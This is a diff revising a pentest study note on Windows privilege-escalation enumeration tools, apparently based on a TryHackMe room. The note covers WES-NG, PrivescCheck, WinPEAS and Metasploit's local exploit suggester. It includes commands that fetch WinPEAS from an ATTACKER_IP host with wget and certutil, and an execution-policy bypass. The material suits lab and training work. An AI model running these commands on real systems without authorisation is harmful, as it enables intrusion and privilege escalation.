@@ -1,53 +1,57 @@
 ---
 title: "Windows Automated Enumeration Tools"
 created: 2026-11-16
-updated: 2026-12-24
+updated: 2026-12-25
 type: tool
 tags: [enumeration, windows, privesc, tool]
 ---
 
-Automated tools for Windows privilege escalation enumeration. Same principle as Linux — they speed up Phase 2 but don't replace understanding. No single tool catches everything.
-
----
+Enumeration tools run a large set of known checks quickly and consistently. Each tool has gaps and reports false positives, so verify the findings manually.
 
 ## Tool Comparison
 
-| Tool | Type | Runs On | What It Does |
-|------|------|---------|-------------|
-| **WinPEAS** | Binary (.exe) | Target | Comprehensive enumeration — misconfigs, weak perms, credentials, CVEs. Color-coded output |
-| **PrivescCheck** | PowerShell script | Target | Similar coverage to WinPEAS without needing a binary. Good when executables are flagged by AV |
-| **WES-NG** | Python script | Attacker | Compares `systeminfo` output against a CVE database. Runs on your machine — nothing touches the target |
-| **PowerUp** | PowerShell (PowerSploit) | Target | Focused on service misconfigurations, unquoted paths, and DLL hijacking. Archived in January 2021, so prefer PrivescCheck |
+| Tool | Type | Runs on | Covers | Use when |
+|------|------|---------|--------|----------|
+| **WES-NG** | Python script | Your machine | Missing patches and their CVEs | You can't or don't want to run a tool on the target |
+| **PrivescCheck** | PowerShell script | Target | Misconfigurations, weak permissions, stored credentials | An EXE would be blocked or detected |
+| **WinPEAS** | EXE | Target | The same areas with more checks | You can run any program |
+| **local_exploit_suggester** | Metasploit module | Meterpreter session | Local exploit modules that match the host | A session already exists |
+| **PowerUp** | PowerShell script (PowerSploit) | Target | Service misconfigurations, unquoted paths, DLL hijacking | Archived in January 2021, so prefer PrivescCheck |
 
 ---
 
-## WinPEAS
+## WES-NG
 
-The most comprehensive option. Highlights findings by severity using colors.
+Windows Exploit Suggester - Next Generation runs on your own machine. It compares the output of `systeminfo` with a database of Microsoft updates and CVEs, so only a standard Windows command runs on the target.
+
+On the target:
 
 ```cmd
-winpeas.exe > output.txt
+systeminfo > systeminfo.txt
 ```
 
-Always redirect to a file — the output is massive and scrolls past quickly. Review it after.
+Transfer the file, then on your machine:
 
-**AV warning:** WinPEAS is well-known and frequently flagged by antivirus. If it gets deleted on upload, try PrivescCheck instead.
+```bash
+# Update the database first
+wes.py --update
 
-### Getting it on target
+wes.py systeminfo.txt
+```
 
-```powershell
-# From PowerShell on target
-wget http://ATTACKER_IP:8000/winpeas.exe -O winpeas.exe
+It covers Windows XP to 11 and the matching Windows Server versions. It checks patches only, not misconfigurations or stored credentials.
 
-# Or via certutil
-certutil -urlcache -f http://ATTACKER_IP:8000/winpeas.exe winpeas.exe
+Expect **false positives**, because Microsoft's own feed is often incomplete about which update replaces which. Check the results against the Update Catalog before trying anything:
+
+```bash
+wes.py systeminfo.txt --muc-lookup
 ```
 
 ---
 
 ## PrivescCheck
 
-PowerShell-based alternative — no binary to flag. Requires bypassing execution policy.
+Load the script into a PowerShell session and call its function. The first line lifts the execution policy for the current process only:
 
 ```powershell
 Set-ExecutionPolicy Bypass -Scope process -Force
@@ -58,38 +62,37 @@ Invoke-PrivescCheck
 Invoke-PrivescCheck -Extended -Report TXT,HTML
 ```
 
-Good for environments where dropping `.exe` files triggers alerts.
+Antivirus software can still detect the script, because AMSI submits PowerShell code to the scanner before it runs.
 
 ---
 
-## WES-NG (Windows Exploit Suggester - Next Generation)
+## WinPEAS
 
-Runs entirely on your attacker machine. Needs only `systeminfo` output from the target.
+WinPEAS has the broadest coverage and color-codes its findings, with red marking the most relevant ones. The output is very long, so redirect it to a file:
 
-```bash
-# Update the database first
-wes.py --update
-
-# On target: save systeminfo to a file
-systeminfo > systeminfo.txt
-
-# Transfer systeminfo.txt to attacker, then:
-wes.py systeminfo.txt
+```cmd
+winpeas.exe > output.txt
 ```
 
-Compares installed patches against known CVEs. Useful for identifying missing patches without running anything suspicious on the target. It covers Windows XP to 11 and the matching Windows Server versions.
+### Transfer to the Target
 
-Expect **false positives**, because Microsoft's own feed is often incomplete about which update replaces which. Check the results against the Update Catalog before trying anything:
+Serve the binary from your machine and download it on the target:
 
-```bash
-wes.py systeminfo.txt --muc-lookup
+```powershell
+# From PowerShell on target
+wget http://ATTACKER_IP:8000/winpeas.exe -O winpeas.exe
+
+# Or via certutil
+certutil -urlcache -f http://ATTACKER_IP:8000/winpeas.exe winpeas.exe
 ```
+
+WinPEAS is widely detected by antivirus software. If the file is removed after the download, use PrivescCheck instead.
 
 ---
 
 ## Metasploit
 
-If you already have a Meterpreter session:
+The local exploit suggester runs the check routine of each local exploit module against the host behind a Meterpreter session:
 
 ```
 use multi/recon/local_exploit_suggester
@@ -97,16 +100,17 @@ set SESSION <session_id>
 run
 ```
 
-Checks for applicable local privilege escalation modules based on the target system.
+A reported module isn't guaranteed to work. A failed kernel exploit can crash the host, so try misconfigurations first.
 
 ---
 
 ## Workflow
 
-1. **WinPEAS or PrivescCheck** — run on target for broad enumeration
-2. **WES-NG** — run on attacker machine for patch-based CVE matching
-3. **Manual verification** — confirm findings, check permissions, test exploitability
-4. **Metasploit** — if you have a Meterpreter session, use the local exploit suggester as a complement
+1. Run **PrivescCheck** or **WinPEAS** on the target for broad enumeration.
+2. Run **WES-NG** on your machine to find missing patches.
+3. Verify the findings manually, for example with `icacls`, `sc qc` or `schtasks`. Give priority to services, tasks and programs that run as SYSTEM or an administrator.
+4. With a Meterpreter session, run **local_exploit_suggester** as an addition.
+5. Exploit the finding that changes the least on the host.
 
 ---
 
@@ -122,3 +126,4 @@ Checks for applicable local privilege escalation modules based on the target sys
 - [PrivescCheck: project repository](https://github.com/itm4n/PrivescCheck)
 - [WES-NG: project repository](https://github.com/bitsadmin/wesng)
 - [PowerSploit: project repository (archived)](https://github.com/PowerShellMafia/PowerSploit)
+- Based on: TryHackMe, [*Windows Privilege Escalation*](https://tryhackme.com/room/windowsprivesc20)
